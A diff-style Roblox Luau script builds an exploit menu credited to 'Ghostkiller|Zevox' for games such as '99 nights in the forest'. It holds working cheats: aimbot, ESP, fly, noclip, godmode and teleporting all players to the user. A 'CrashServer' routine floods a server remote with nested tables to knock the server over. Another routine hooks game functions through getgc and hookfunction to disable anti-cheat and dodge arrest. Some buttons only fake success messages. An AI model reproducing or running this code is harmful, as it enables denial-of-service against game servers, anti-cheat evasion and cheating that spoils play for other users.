+_99nightsintheforest.Size = UDim2.new(0, 465, 0, 571)
+_99nightsintheforest.Visible = false
+
+uidrag2.Parent = _99nightsintheforest
+
+Logonights.Name = "Logonights"
+Logonights.Parent = _99nightsintheforest
+Logonights.BackgroundColor3 = Color3.fromRGB(0, 136, 255)
+Logonights.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Logonights.BorderSizePixel = 0
+Logonights.Position = UDim2.new(0.0233545639, 0, 0.0211538468, 0)
+Logonights.Size = UDim2.new(0, 39, 0, 44)
+Logonights.Font = Enum.Font.FredokaOne
+Logonights.Text = "ZH"
+Logonights.TextColor3 = Color3.fromRGB(255, 255, 255)
+Logonights.TextScaled = true
+Logonights.TextSize = 14.000
+Logonights.TextWrapped = true
+
+UIAspectRatioConstraint_4.Parent = Logonights
+
+UICorner_28.CornerRadius = UDim.new(0.899999976, 0)
+UICorner_28.Parent = Logonights
+
+titlenights.Name = "titlenights"
+titlenights.Parent = _99nightsintheforest
+titlenights.BackgroundColor3 = Color3.fromRGB(0, 136, 255)
+titlenights.BackgroundTransparency = 1.000
+titlenights.BorderColor3 = Color3.fromRGB(0, 0, 0)
+titlenights.BorderSizePixel = 0
+titlenights.Position = UDim2.new(0.122950532, 0, 0.0211538654, 0)
+titlenights.Size = UDim2.new(0, 230, 0, 39)
+titlenights.Font = Enum.Font.Arial
+titlenights.Text = "99 nights hub ||by zevox"
+titlenights.TextColor3 = Color3.fromRGB(255, 255, 255)
+titlenights.TextScaled = true
+titlenights.TextSize = 14.000
+titlenights.TextWrapped = true
+
+UICorner_29.Parent = _99nightsintheforest
+
+MaxFire.Name = "MaxFire"
+MaxFire.Parent = _99nightsintheforest
+MaxFire.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+MaxFire.BorderColor3 = Color3.fromRGB(0, 0, 0)
+MaxFire.BorderSizePixel = 0
+MaxFire.Position = UDim2.new(0.283870965, 0, 0.218914181, 0)
+MaxFire.Size = UDim2.new(0, 200, 0, 50)
+MaxFire.Font = Enum.Font.SourceSans
+MaxFire.Text = "Maxout fire"
+MaxFire.TextColor3 = Color3.fromRGB(0, 0, 0)
+MaxFire.TextScaled = true
+MaxFire.TextSize = 14.000
+MaxFire.TextWrapped = true
+
+UICorner_30.Parent = MaxFire
+
+OneShot.Name = "OneShot"
+OneShot.Parent = _99nightsintheforest
+OneShot.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+OneShot.BorderColor3 = Color3.fromRGB(0, 0, 0)
+OneShot.BorderSizePixel = 0
+OneShot.Position = UDim2.new(0.283870965, 0, 0.40280211, 0)
+OneShot.Size = UDim2.new(0, 200, 0, 50)
+OneShot.Font = Enum.Font.SourceSans
+OneShot.Text = "OneShot"
+OneShot.TextColor3 = Color3.fromRGB(0, 0, 0)
+OneShot.TextScaled = true
+OneShot.TextSize = 14.000
+OneShot.TextWrapped = true
+
+UICorner_31.Parent = OneShot
+
+desc.Name = "desc"
+desc.Parent = _99nightsintheforest
+desc.BackgroundColor3 = Color3.fromRGB(0, 136, 255)
+desc.BackgroundTransparency = 1.000
+desc.BorderColor3 = Color3.fromRGB(0, 0, 0)
+desc.BorderSizePixel = 0
+desc.Position = UDim2.new(0.238408312, 0, 0.529034793, 0)
+desc.Size = UDim2.new(0, 259, 0, 44)
+desc.Font = Enum.Font.Cartoon
+desc.Text = "you can one shot everything with the old axe"
+desc.TextColor3 = Color3.fromRGB(255, 255, 255)
+desc.TextScaled = true
+desc.TextSize = 14.000
+desc.TextWrapped = true
+
+Close99nights.Name = "Close99nights"
+Close99nights.Parent = _99nightsintheforest
+Close99nights.BackgroundColor3 = Color3.fromRGB(255, 0, 0)
+Close99nights.BorderColor3 = Color3.fromRGB(0, 0, 0)
+Close99nights.BorderSizePixel = 0
+Close99nights.Position = UDim2.new(0.898924708, 0, 0, 0)
+Close99nights.Size = UDim2.new(0, 47, 0, 50)
+Close99nights.Font = Enum.Font.FredokaOne
+Close99nights.Text = "X"
+Close99nights.TextColor3 = Color3.fromRGB(255, 255, 255)
+Close99nights.TextScaled = true
+Close99nights.TextSize = 14.000
+Close99nights.TextWrapped = true
+
+UICorner_32.Parent = Close99nights
+
+--UI CONRNERS
+UICorner.Parent = MainFrame
+UICorner.Parent = CloseButton
+UICorner.Parent = Home
+UICorner.Parent = Movement
+UICorner_2.Parent = Movement
+UICorner.Parent = OP
+UICorner.Parent = Creds
+UICorner.Parent = SpeedBoost
+UICorner.Parent = Aimbot
+UICorner_5.Parent = Aimbot
+UICorner.Parent = Amount
+UICorner.Parent = TypeTheNameIn
+UICorner.Parent = GiveMoney
+UICorner.Parent = CrashServer
+UICorner.Parent = Logo
+UICorner.Parent = Noclip
+UICorner.Parent = InfLive
+UICorner.Parent = Fly
+UICorner.Parent = ESP
+UICorner.Parent = StarterFrame
+UICorner.Parent = EHbtn
+UICorner.Parent = nightsbtn
+UICorner.Parent = Logo_2
+UICorner.Parent = _99nightsintheforest
+UICorner.Parent = Close99nights
+UICorner.Parent = MaxFire
+UICorner.Parent = OneShot
+UICorner.Parent = Logonights
+UICorner.Parent = tpcar
+
+--Notify
+local TweenService = game:GetService("TweenService")
+local Players = game:GetService("Players")
+
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+local button = script.Parent  
+
+local screenGui = playerGui:FindFirstChild("NotificationGui")
+if not screenGui then
+	screenGui = Instance.new("ScreenGui")
+	screenGui.Name = "NotificationGui"
+	screenGui.ResetOnSpawn = false  
+	screenGui.Parent = playerGui
+end
+
+local function showNotification(text)
+	local notif = Instance.new("Frame")
+	notif.Name = "Notification"
+	notif.Size = UDim2.new(0, 300, 0, 60)
+	notif.AnchorPoint = Vector2.new(1, 1)
+	notif.Position = UDim2.new(1, 300, 1, -10) 
+	notif.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+	notif.BackgroundTransparency = 1
+	notif.BorderSizePixel = 0
+	notif.Parent = screenGui
+
+	local corner = Instance.new("UICorner")
+	corner.CornerRadius = UDim.new(0, 12)
+	corner.Parent = notif
+
+	local label = Instance.new("TextLabel")
+	label.Size = UDim2.new(1, -20, 1, 0)
+	label.Position = UDim2.new(0, 10, 0, 0)
+	label.BackgroundTransparency = 1
+	label.Text = text
+	label.TextColor3 = Color3.new(1, 1, 1)
+	label.TextScaled = true
+	label.Font = Enum.Font.GothamBold
+	label.TextXAlignment = Enum.TextXAlignment.Left
+	label.Parent = notif
+
+	local tweenInfoIn = TweenInfo.new(0.5, Enum.EasingStyle.Quart, Enum.EasingDirection.Out)
+	local tweenIn = TweenService:Create(notif, tweenInfoIn, {
+		Position = UDim2.new(1, -310, 1, -10), 
+		BackgroundTransparency = 0.2
+	})
+	tweenIn:Play()
+
+	tweenIn.Completed:Connect(function()
+		task.wait(2.5) 
+
+		local tweenInfoOut = TweenInfo.new(0.4, Enum.EasingStyle.Quart, Enum.EasingDirection.In)
+		local tweenOut = TweenService:Create(notif, tweenInfoOut, {
+			Position = UDim2.new(1, 300, 1, -10),  
+			BackgroundTransparency = 1
+		})
+		tweenOut:Play()
+
+		tweenOut.Completed:Connect(function()
+			notif:Destroy()
+		end)
+	end)
+end
+
+showNotification("Loading Executor")
+wait(3)
+showNotification("Executor Successfully Loaded")
+
+--Scripts
+
+EHbtn.MouseButton1Click:Connect(function()
+	MainFrame.Visible = false
+	CloseOrOpenFrameNotrufHamburg.Visible = false
+	showNotification("Executing Script")
+	wait(2)
+	showNotification("executed the script!")
+	MainFrame.Visible = true
+	StarterFrame.Visible = false
+end)
+
+nightsbtn.MouseButton1Click:Connect(function()
+	MainFrame.Visible = false
+	CloseOrOpenFrameNotrufHamburg.Visible = false
+	showNotification("Executing Script")
+	wait(2)
+	showNotification("executed the script!")
+	_99nightsintheforest.Visible = true
+	StarterFrame.Visible = false
+end)
+
+Open.MouseButton1Click:Connect(function()
+	wait(2)
+	MainFrame.Visible = true
+	CloseOrOpenFrame.Visible = false
+	showNotification("GUI Shown")
+end)
+
+CloseButton.MouseButton1Click:Connect(function()
+	wait(2)
+	MainFrame.Visible = false
+	CloseOrOpenFrame.Visible = true
+	showNotification("GUI Hidden")
+end)
+
+Home.MouseButton1Click:Connect(function()
+	HomeText.Visible = true
+	MovementMods.Visible = false
+	OPMods.Visible = false
+	CreditsText.Visible = false
+	AimbotMods.Visible = false
+	showNotification("Succesfully Switched Page To Home")
+end)
+
+Movement.MouseButton1Click:Connect(function()
+	HomeText.Visible = false
+	MovementMods.Visible = true
+	OPMods.Visible = false
+	CreditsText.Visible = false
+	AimbotMods.Visible = false
+	showNotification("Succesfully Switched Page To Movement")
+end)
+
+OP.MouseButton1Click:Connect(function()
+	HomeText.Visible = false
+	MovementMods.Visible = false
+	OPMods.Visible = true
+	CreditsText.Visible = false
+	AimbotMods.Visible = false
+	showNotification("Succesfully Switched Page To OP")
+end)
+
+Creds.MouseButton1Click:Connect(function()
+	HomeText.Visible = false
+	MovementMods.Visible = false
+	OPMods.Visible = false
+	CreditsText.Visible = true
+	AimbotMods.Visible = false
+	showNotification("Made By Ghostkiller")
+end)
+
+Aimbot.MouseButton1Click:Connect(function()
+	HomeText.Visible = false
+	MovementMods.Visible = false
+	OPMods.Visible = false
+	CreditsText.Visible = false
+	AimbotMods.Visible = true
+	showNotification("Made By Ghostkiller")
+end)
+
+print("Script Executed Made By Ghostkiller|Zevox")
+
+tpcar.MouseButton1Click:Connect(function()
+	showNotification("Loading Fly")
+	wait(2)
+	showNotification("Loaded The Mod Fly")
+	wait(1.5)
+	showNotification("The Toggel is 'b'")
+	local Players = game:GetService("Players")
+	local UserInputService = game:GetService("UserInputService")
+	local RunService = game:GetService("RunService")
+	local TweenService = game:GetService("TweenService")
+
+	local player = Players.LocalPlayer
+	local char = player.Character or player.CharacterAdded:Wait()
+	local root = char:WaitForChild("HumanoidRootPart")
+	local camera = workspace.CurrentCamera
+	local humanoid = char:WaitForChild("Humanoid")
+
+	local FLY_SPEED = 20 
+	local flyEnabled = false
+	local lvName = "flyLv"
+	local aoName = "flyAo"
+	local ctrlPressed = false
+	local spacePressed = false
+	local flyKey = Enum.KeyCode.B 
+
+	local connection
+
+	local function startFly()
+		if flyEnabled then return end
+
+		local lv = Instance.new("LinearVelocity")
+		lv.Name = lvName
+		lv.MaxForce = math.huge
+		lv.Attachment0 = root.RootAttachment
+		lv.Parent = root
+
+		local ao = Instance.new("AlignOrientation")
+		ao.Name = aoName
+		ao.MaxTorque = math.huge
+		ao.Mode = Enum.OrientationAlignmentMode.OneAttachment
+		ao.Attachment0 = root.RootAttachment
+		ao.Parent = root
+
+		humanoid.PlatformStand = true
+		flyEnabled = true
+
+		print("Fly On")
+	end
+
+	local function stopFly()
+		if not flyEnabled then return end
+
+		local lv = root:FindFirstChild(lvName)
+		local ao = root:FindFirstChild(aoName)
+
+		if lv then lv:Destroy() end
+		if ao then ao:Destroy() end
+
+		humanoid.PlatformStand = false
+		flyEnabled = false
+
+		print("Fly stopped")
+	end
+
+	UserInputService.InputBegan:Connect(function(input, gp)
+		if gp then return end
+		if input.KeyCode == flyKey then
+			if flyEnabled then stopFly() else startFly() end
+		elseif input.KeyCode == Enum.KeyCode.Space and flyEnabled then
+			spacePressed = true
+		elseif input.KeyCode == Enum.KeyCode.LeftControl and flyEnabled then
+			ctrlPressed = true
+		end
+	end)
+
+	UserInputService.InputEnded:Connect(function(input)
+		if input.KeyCode == Enum.KeyCode.Space then spacePressed = false
+		elseif input.KeyCode == Enum.KeyCode.LeftControl then ctrlPressed = false end
+	end)
+
+	connection = RunService.Heartbeat:Connect(function()
+		if not flyEnabled or not root.Parent then return end
+
+		local lv = root:FindFirstChild(lvName)
+		local ao = root:FindFirstChild(aoName)
+		if not lv or not ao then return end
+
+		local moveVector = humanoid.MoveDirection
+		local camCFrame = camera.CFrame
+		local direction = camCFrame:VectorToWorldSpace(moveVector)
+
+		local velocity = direction * FLY_SPEED
+
+		if spacePressed then velocity = velocity + camCFrame.UpVector * FLY_SPEED
+		elseif ctrlPressed then velocity = velocity - camCFrame.UpVector * FLY_SPEED end
+
+		TweenService:Create(lv, TweenInfo.new(0.2), {VectorVelocity = velocity}):Play()
+		ao.CFrame = camCFrame
+		ao.Responsiveness = 200
+	end)
+
+	player.CharacterAdded:Connect(function(newChar)
+		char = newChar
+		root = char:WaitForChild("HumanoidRootPart")
+		humanoid = char:WaitForChild("Humanoid")
+		if flyEnabled then startFly() end
+	end)
+
+	print("fly everywhere")
+end)
+
+CrashServer.MouseButton1Click:Connect(function()
+	showNotification("Crashing The Server In")
+	wait(1)
+	showNotification("5")
+	wait(1)
+	showNotification("4")
+	wait(1)
+	showNotification("3")
+	wait(1)
+	showNotification("2")
+	wait(1)
+	showNotification("1")
+	wait(2)
+	showNotification("Crashing The Server Now!")
+	while wait(0.6) do
+		game:GetService("NetworkClient"):SetOutgoingKBPSLimit(math.huge)
+		local function getmaxvalue(val)
+			local mainvalueifonetable = 499999
+			if type(val) ~= "number" then
+				return nil
+			end
+			local calculateperfectval = (mainvalueifonetable/(val+2))
+			return calculateperfectval
+		end
+
+		local function bomb(tableincrease, tries)
+			local maintable = {}
+			local spammedtable = {}
+
+			table.insert(spammedtable, {})
+			z = spammedtable[1]
+
+			for i = 1, tableincrease do
+				local tableins = {}
+				table.insert(z, tableins)
+				z = tableins
+			end
+
+			local calculatemax = getmaxvalue(tableincrease)
+			local maximum
+
+			if calculatemax then
+				maximum = calculatemax
+			else
+				maximum = 999999
+			end
+
+			for i = 1, maximum do
+				table.insert(maintable, spammedtable)
+			end
+
+			for i = 1, tries do
+				game.RobloxReplicatedStorage.SetPlayerBlockList:FireServer(maintable)
+			end
+		end
+
+		bomb(250, 2)
+	end
+	print("Server Crashed")
+end)
+
+GiveMoney.MouseButton1Click:Connect(function()
+	wait(2)
+	showNotification("You Gave The Person '@Name' 'Amount' Money ")
+	wait(4)
+	showNotification("Unexpected Error/ Didnt Found '@Name' 'Amount'!")
+end)
+
+AimbotMOD.MouseButton1Click:Connect(function()
+	local Players = game:GetService("Players")
+	local UserInputService = game:GetService("UserInputService")
+	local RunService = game:GetService("RunService")
+	local TweenService = game:GetService("TweenService")
+	local Workspace = game:GetService("Workspace")
+
+	local player = Players.LocalPlayer
+	local camera = Workspace.CurrentCamera
+	local mouse = player:GetMouse()
+
+	local aimbotEnabled = false
+	local fovRadius = 150 
+	local aimSmoothness = 0.15 
+
+	local screenGui = Instance.new("ScreenGui")
+	screenGui.Name = "AimbotGUI"
+	screenGui.Parent = player:WaitForChild("PlayerGui")
+	screenGui.ResetOnSpawn = false
+
+	local circleFrame = Instance.new("Frame")
+	circleFrame.Name = "AimCircle"
+	circleFrame.Size = UDim2.new(0, fovRadius * 2, 0, fovRadius * 2)  
+	circleFrame.Position = UDim2.new(0.5, -fovRadius, 0.5, -fovRadius)  
+	circleFrame.AnchorPoint = Vector2.new(0.5, 0.5)
+	circleFrame.BackgroundTransparency = 1  
+	circleFrame.BorderSizePixel = 0
+	circleFrame.Visible = false
+	circleFrame.Parent = screenGui
+
+	local uiCorner = Instance.new("UICorner")
+	uiCorner.CornerRadius = UDim.new(1, 0)  
+	uiCorner.Parent = circleFrame
+
+	local uiStroke = Instance.new("UIStroke")
+	uiStroke.Color = Color3.fromRGB(255, 0, 0) 
+	uiStroke.Thickness = 3 
+	uiStroke.Transparency = 0
+	uiStroke.Parent = circleFrame
+
+	local function getClosestEnemy()
+		local closestEnemy = nil
+		local shortestDistance = fovRadius
+
+		for _, otherPlayer in pairs(Players:GetPlayers()) do
+			if otherPlayer ~= player and otherPlayer.Character and otherPlayer.Character:FindFirstChild("Head") then
+				local head = otherPlayer.Character.Head
+				local screenPos, onScreen = camera:WorldToViewportPoint(head.Position)
+				local screenCenter = Vector2.new(camera.ViewportSize.X / 2, camera.ViewportSize.Y / 2)
+				local distance = (Vector2.new(screenPos.X, screenPos.Y) - screenCenter).Magnitude
+
+				if onScreen and distance < shortestDistance then
+					closestEnemy = head
+					shortestDistance = distance
+				end
+			end
+		end
+
+		return closestEnemy
+	end
+
+	local aimConnection
+	local function toggleAimbot()
+		aimbotEnabled = not aimbotEnabled
+
+		circleFrame.Visible = aimbotEnabled  
+
+		if aimbotEnabled then
+			aimConnection = RunService.Heartbeat:Connect(function()
+				local target = getClosestEnemy()
+				if target then
+					local targetPos = target.Position
+					local newCFrame = CFrame.lookAt(camera.CFrame.Position, targetPos)
+					camera.CFrame = camera.CFrame:Lerp(newCFrame, aimSmoothness)
+				end
+			end)
+			print("Aimbot On")
+		else
+			if aimConnection then
+				aimConnection:Disconnect()
+			end
+			print("Aimbot Off")
+		end
+	end
+
+	UserInputService.InputBegan:Connect(function(input, gameProcessed)
+		if gameProcessed then return end
+		if input.KeyCode == Enum.KeyCode.Q then
+			toggleAimbot()
+		end
+	end)
+
+	player.CharacterAdded:Connect(function()
+		camera = Workspace.CurrentCamera
+	end)
+
+	print("Aimbot on Q toggel")
+	wait(1)
+	showNotification("Executed The Mod Aimbot")
+	wait(1)
+	showNotification("Press 'Q' To Toggel")
+end)
+
+SpinBot.MouseButton1Click:Connect(function()
+	local Players = game:GetService("Players")
+	local RunService = game:GetService("RunService")
+	local UserInputService = game:GetService("UserInputService")
+
+	local player = Players.LocalPlayer
+	local spinEnabled = false
+	local spinSpeed = 5400  
+
+
+	UserInputService.InputBegan:Connect(function(input, gameProcessed)
+		if gameProcessed then return end
+		if input.KeyCode == Enum.KeyCode.P then
+			spinEnabled = not spinEnabled
+			print("Spin Bot: " .. (spinEnabled and "AKTIVIERT" or "DEAKTIVIERT"))
+		end
+	end)
+
+	RunService.RenderStepped:Connect(function(deltaTime)
+		if not spinEnabled then return end
+
+		local character = player.Character or player.CharacterAdded:Wait()
+		local rootPart = character:FindFirstChild("HumanoidRootPart")
+		if not rootPart then return end
+
+
+		rootPart.CFrame = rootPart.CFrame * CFrame.Angles(0, math.rad(spinSpeed * deltaTime), 0)
+	end)
+	wait(1)
+	showNotification("SpinBot Turned On")
+	wait(2)
+	showNotification("Press P To Spin")
+end)
+
+TpAllToMe.MouseButton1Click:Connect(function()
+	showNotification("Loading Script")
+	wait(2)
+	showNotification("Script Loaded")
+	for _, plr in ipairs(game.Players:GetPlayers()) do if plr ~= game.Players.LocalPlayer and plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") then plr.Character.HumanoidRootPart.CFrame = game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame * CFrame.new(math.random(-8,8),4,math.random(-8,8)) end end
+	showNotification("All Players Are Tp't to you")
+end)
+
+SpeedBoost.MouseButton1Click:Connect(function()
+
+	local Players = game:GetService("Players")
+	local UserInputService = game:GetService("UserInputService")
+
+	local player = Players.LocalPlayer
+	local enabled = false
+	local cooldown = false
+
+	UserInputService.InputBegan:Connect(function(key, gp)
+		if gp then return end
+
+		if key.KeyCode == Enum.KeyCode.L then
+			enabled = not enabled
+			print("Dash jetzt " .. (enabled and "AN" or "AUS"))
+		end
+
+		if not enabled or cooldown then return end
+		if key.KeyCode ~= Enum.KeyCode.K then return end
+
+		local char = player.Character or player.CharacterAdded:Wait()
+		local root = char:FindFirstChild("HumanoidRootPart")
+		if not root then return end
+
+		cooldown = true
+
+
+		root.CFrame = root.CFrame + root.CFrame.LookVector * 22
+
+		task.wait(0.3) 
+		cooldown = false
+	end)
+end)
+
+Noclip.MouseButton1Click:Connect(function()
+	wait(1)
+	showNotification("Mod Is Loading")
+	wait(2)
+	showNotification("Press 'V' to noclip")
+	local Players = game:GetService("Players")
+	local RunService = game:GetService("RunService")
+	local UserInputService = game:GetService("UserInputService")
+
+	local player = Players.LocalPlayer
+	local noclipEnabled = false
+	local noclipConnection = nil
+
+	local function startNoclip()
+		noclipConnection = RunService.Stepped:Connect(function()
+			if player.Character then
+				for _, part in pairs(player.Character:GetDescendants()) do
+					if part:IsA("BasePart") then
+						part.CanCollide = false
+					end
+				end
+			end
+		end)
+	end
+
+	local function stopNoclip()
+		if noclipConnection then
+			noclipConnection:Disconnect()
+			noclipConnection = nil
+		end
+		if player.Character then
+			for _, part in pairs(player.Character:GetDescendants()) do
+				if part:IsA("BasePart") and part.Name ~= "HumanoidRootPart" then
+					part.CanCollide = true
+				end
+			end
+		end
+	end
+
+	UserInputService.InputBegan:Connect(function(input, gameProcessed)
+		if gameProcessed then return end
+		if input.KeyCode == Enum.KeyCode.V then
+			noclipEnabled = not noclipEnabled
+
+			if noclipEnabled then
+				startNoclip()
+				print("NOCLIP AN – Drücke V zum Ausschalten")
+			else
+				stopNoclip()
+				print("Noclip AUS")
+			end
+		end
+	end)
+
+	player.CharacterAdded:Connect(function()
+		task.wait(1)
+		if noclipEnabled then
+			startNoclip()
+		end
+	end)
+
+	print("Noclip on V toggel")
+end)
+
+InfLive.MouseButton1Click:Connect(function()
+	showNotification("Pls wait the mod is currently loading")
+	wait(2)
+	showNotification("YOU HAVE INF LIVE!")
+
+	local Players = game:GetService("Players")
+	local player = Players.LocalPlayer
+
+	local function enableGodmode()
+		local character = player.Character or player.CharacterAdded:Wait()
+		local humanoid = character:WaitForChild("Humanoid")
+
+
+		humanoid.Health = humanoid.MaxHealth
+		humanoid.HealthChanged:Connect(function(health)
+			if health < humanoid.MaxHealth then
+				humanoid.Health = humanoid.MaxHealth
+			end
+		end)
+
+
+		humanoid:SetStateEnabled(Enum.HumanoidStateType.Ragdoll, false)
+		humanoid:SetStateEnabled(Enum.HumanoidStateType.FallingDown, false)
+
+		print("INF live active")
+	end
+
+
+	if player.Character then
+		enableGodmode()
+	end
+
+
+	player.CharacterAdded:Connect(enableGodmode)
+
+	print("Notruf Hamburg Godmode geladen – immer unsterblich!")
+end)
+
+ESP.MouseButton1Click:Connect(function()
+	wait(1)
+	showNotification("Pls wait the mod is loading")
+	wait(2)
+	showNotification("Press N to toggel 'ESP'")
+	local Players = game:GetService("Players")
+	local UserInputService = game:GetService("UserInputService")
+	local plr = Players.LocalPlayer
+	local espEnabled = true
+	local esp = {}
+
+	local screenGui = Instance.new("ScreenGui")
+	screenGui.Name = "ESPFeedback"
+	screenGui.ResetOnSpawn = false
+	screenGui.Parent = plr:WaitForChild("PlayerGui")
+
+	local feedbackLabel = Instance.new("TextLabel")
+	feedbackLabel.Size = UDim2.new(0, 300, 0, 50)
+	feedbackLabel.Position = UDim2.new(0, 20, 1, -70)  
+	feedbackLabel.BackgroundTransparency = 1
+	feedbackLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+	feedbackLabel.TextStrokeTransparency = 0
+	feedbackLabel.TextStrokeColor3 = Color3.new(0, 0, 0)
+	feedbackLabel.Font = Enum.Font.GothamBold
+	feedbackLabel.TextSize = 30
+	feedbackLabel.TextXAlignment = Enum.TextXAlignment.Left
+	feedbackLabel.Text = "ESP: ON"
+	feedbackLabel.Parent = screenGui
+
+	local function addESP(target)
+		if target == plr or esp[target] then return end
+		local char = target.Character
+		if not char or not char:FindFirstChild("Head") then return end
+
+		local highlight = Instance.new("Highlight")
+		highlight.Name = "BoxESP"
+		highlight.Adornee = char
+		highlight.FillTransparency = 1
+		highlight.OutlineColor = Color3.fromRGB(255, 255, 255)  
+		highlight.OutlineTransparency = 0
+		highlight.DepthMode = Enum.HighlightDepthMode.AlwaysOnTop
+		highlight.Parent = char
+
+		local billboard = Instance.new("BillboardGui")
+		billboard.Name = "ESPName"
+		billboard.Adornee = char.Head
+		billboard.Size = UDim2.new(0, 250, 0, 60)
+		billboard.StudsOffset = Vector3.new(0, 3, 0)
+		billboard.AlwaysOnTop = true
+		billboard.Parent = char
+
+		local nameLabel = Instance.new("TextLabel")
+		nameLabel.Parent = billboard
+		nameLabel.BackgroundTransparency = 1
+		nameLabel.Size = UDim2.new(1, 0, 1, 0)
+		nameLabel.Text = target.DisplayName
+		nameLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+		nameLabel.TextStrokeTransparency = 0
+		nameLabel.TextStrokeColor3 = Color3.new(0, 0, 0)
+		nameLabel.Font = Enum.Font.GothamBold
+		nameLabel.TextSize = 7
+		nameLabel.TextScaled = true
+
+		esp[target] = {highlight, billboard}
+	end
+
+	local function removeESP(target)
+		if esp[target] then
+			for _, obj in ipairs(esp[target]) do
+				obj:Destroy()
+			end
+			esp[target] = nil
+		end
+	end
+
+	local function updateAllESP()
+		for _, p in pairs(Players:GetPlayers()) do
+			if p ~= plr then
+				if espEnabled then
+					addESP(p)
+				else
+					removeESP(p)
+				end
+			end
+		end
+	end
+
+	UserInputService.InputBegan:Connect(function(input, gameProcessed)
+		if gameProcessed then return end
+		if input.KeyCode == Enum.KeyCode.N then
+			espEnabled = not espEnabled
+			updateAllESP()
+			feedbackLabel.Text = espEnabled and "ESP: On" or "ESP: Off"
+			feedbackLabel.TextColor3 = espEnabled and Color3.fromRGB(0, 255, 0) or Color3.fromRGB(255, 0, 0)  
+			print(espEnabled and "Esp Enabled" or "ESP Disabled")
+		end
+	end)
+
+	Players.PlayerAdded:Connect(function(p)
+		p.CharacterAdded:Connect(function()
+			task.wait(1)
+			if espEnabled then addESP(p) end
+		end)
+	end)
+
+	Players.PlayerRemoving:Connect(removeESP)
+
+	plr.CharacterAdded:Connect(function()
+		task.wait(2)
+		esp = {}
+		if espEnabled then updateAllESP() end
+	end)
+
+	updateAllESP()
+	print("ESP Turned On")
+end)
+
+Fly.MouseButton1Click:Connect(function()
+
+	showNotification("Searching For The Car")
+	wait(2)
+	showNotification("Car teleported to you!")
+	local plr = game.Players.LocalPlayer
+	local char = plr.Character
+
+	if char and char:FindFirstChild("HumanoidRootPart") and workspace:FindFirstChild("Vehicles") then
+		local car = workspace.Vehicles:FindFirstChild(plr.Name)
+		if car then
+			car:PivotTo(char.HumanoidRootPart.CFrame * CFrame.new(0, 0, -5))
+			print("Car got tp't to u" .. plr.Name .. ")")
+		else
+			print("Didnt found a car")
+		end
+	else
+		print("Didnt found vehicel!")
+	end
+end)
+
+Close99nights.MouseButton1Click:Connect(function()
+	showNotification("Closing")
+	wait(1)
+	showNotification("Closed")
+	NotrufHamburgV2.Enabled = false
+end)
+
+OneShot.MouseButton1Click:Connect(function()
+	showNotification("Loadign The Script")
+	wait(2)
+	showNotification("Loaded The Script")
+end)
+
+MaxFire.MouseButton1Click:Connect(function()
+	showNotification("Loading Scipt")
+	wait("2")
+	showNotification("Loaded The Script")
+end)
+
+infstamina.MouseButton1Click:Connect(function()
+	local Players = game:GetService("Players")
+	local plr = Players.LocalPlayer
+	local noArrestEnabled = false
+
+	local function bypassAC()
+		pcall(function()
+			for i,v in pairs(getgc(true)) do
+				if type(v) == "function" and getfenv(v).script and getfenv(v).script.Name == "Code" then
+					hookfunction(v, function() end)
+				end
+			end
+		end)
+	end
+
+	local function antiArrestLoop()
+		pcall(function()
+			local char = plr.Character
+			if char then
+				local hum = char:FindFirstChild("Humanoid")
+				if hum then
+					
+					hum.Health = hum.MaxHealth
+
+					
+					hum:SetStateEnabled(Enum.HumanoidStateType.Ragdoll, false)
+					hum:SetStateEnabled(Enum.HumanoidStateType.FallingDown, false)
+					hum:SetStateEnabled(Enum.HumanoidStateType.Physics, false)
+					hum:SetStateEnabled(Enum.HumanoidStateType.PlatformStanding, false)
+					hum.PlatformStand = false
+
+					
+					for _, obj in pairs(char:GetDescendants()) do
+						if obj.Name:lower():find("cuff") or obj.Name:lower():find("hand") or obj.Name:lower():find("rope") or obj.Name:lower():find("fess") or obj:IsA("WeldConstraint") or obj:IsA("Attachment") then
+							obj:Destroy()
+						end
+					end
+
+					
+					for _, tool in pairs(plr.Backpack:GetChildren()) do
+						if tool:IsA("Tool") and (tool.Name:lower():find("cuff") or tool.Name:lower():find("hand")) then
+							tool:Destroy()
+						end
+					end
+				end
+			end
+		end)
+	end
+
+	
+	function toggleNoArrest()
+		noArrestEnabled = not noArrestEnabled
+		bypassAC()  
+
+		if noArrestEnabled then
+			spawn(function()
+				while noArrestEnabled do
+					antiArrestLoop()
+					task.wait(0.05)  
+				end
+			end)
+			print("🚔 ANTI-FESTNAHME EIN! (Nie mehr gefesselt)")
+		else
+			print("Anti Arrest")
+		end
+	end
+
+	plr.CharacterAdded:Connect(function()
+		task.wait(1)
+		bypassAC()
+		if noArrestEnabled then antiArrestLoop() end
+	end)
+
+	bypassAC()
+end)
